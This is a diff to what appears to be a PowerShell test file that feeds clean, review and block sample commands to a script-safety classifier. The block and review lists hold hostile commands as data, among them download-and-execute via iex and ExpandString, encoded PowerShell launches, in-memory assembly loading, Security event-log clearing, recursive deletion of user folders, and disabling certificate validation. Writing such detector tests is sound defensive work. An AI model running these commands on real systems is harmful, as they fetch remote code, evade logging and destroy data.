@@ -7,7 +7,9 @@ $clean = @(
     '$l = New-Object System.Collections.ArrayList; [void]$l.Add(1); [math]::Round(1.234, 1); [datetime]::Now.ToString("yyyy")',
     'Get-Process | ForEach-Object { $_.Name.ToUpper() } | Out-Null; $x = 1 2>$null',
     '1..3 | ForEach-Object -Begin { $s = 0 } -Process { $s += $_ } -End { $s }',
-    '$l = New-Object -TypeName System.Collections.ArrayList'
+    '$l = New-Object -TypeName System.Collections.ArrayList',
+    '[string[]]$names = @("a", "b"); $names[0].Replace("a", "c")',
+    '[pscustomobject]@{ Name = "ok"; Count = [int]"42" }'
 )
 $review = @(
     'Remove-Item C:\Users -Recurse -Force', 'if ($env:OS -eq "Windows_NT") { Set-Content C:\a.txt x }', 'gci C:\ | % Delete',
@@ -25,7 +27,15 @@ $review = @(
     'Get-ChildItem | % ("Del" + "ete")',
     'Get-ChildItem | % -MemberName:Delete',
     './Get-ChildItem',
-    "#Requires -Modules ActiveDirectory`nWrite-Output hi"
+    "#Requires -Modules ActiveDirectory`nWrite-Output hi",
+    '$ExecutionContext.InvokeCommand.ExpandString(''$('' + ''Remove-Item /tmp/x)'')',
+    '$ExecutionContext.SessionState.InvokeProvider.Item.Remove("/tmp/x", $false)',
+    '$global:ExecutionContext.SessionState.LanguageMode = "FullLanguage"',
+    '[System.Diagnostics.ProcessStartInfo]@{ FileName = "calc.exe" }',
+    '[System.IO.StreamWriter]"C:\evil.txt"',
+    '[System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}',
+    '(Get-Item /tmp/x).AppendText()',
+    'Get-PfxCertificate C:\cert.pfx'
 )
 $block = @(
     'iex (iwr http://example.invalid/a.ps1)', 'IEX (New-Object Net.WebClient).DownloadString("http://example.invalid")', 'powershell -nop -enc SQBFAFgA',
@@ -39,7 +49,12 @@ $block = @(
     'C:/Windows/System32/certutil.exe -decode a b',
     'installutil.exe /logfile= payload.dll',
     '$ExecutionContext.InvokeCommand.InvokeScript((iwr http://example.invalid/a.ps1))',
-    "using namespace System.Reflection`n[Assembly]::Load(`$bytes)"
+    '$ExecutionContext.InvokeCommand.ExpandString((iwr http://example.invalid/a.ps1))',
+    "using namespace System.Reflection`n[Assembly]::Load(`$bytes)",
+    '[System.AppDomain]::CurrentDomain.Load($bytes)',
+    'powershell "-enc" SQBFAFgA',
+    "powershell '-e' SQBFAFgA",
+    'wevtutil clear-log Security'
 )
 $rank = @{ info = 0; low = 1; medium = 2; high = 3 }
 $failed = 0
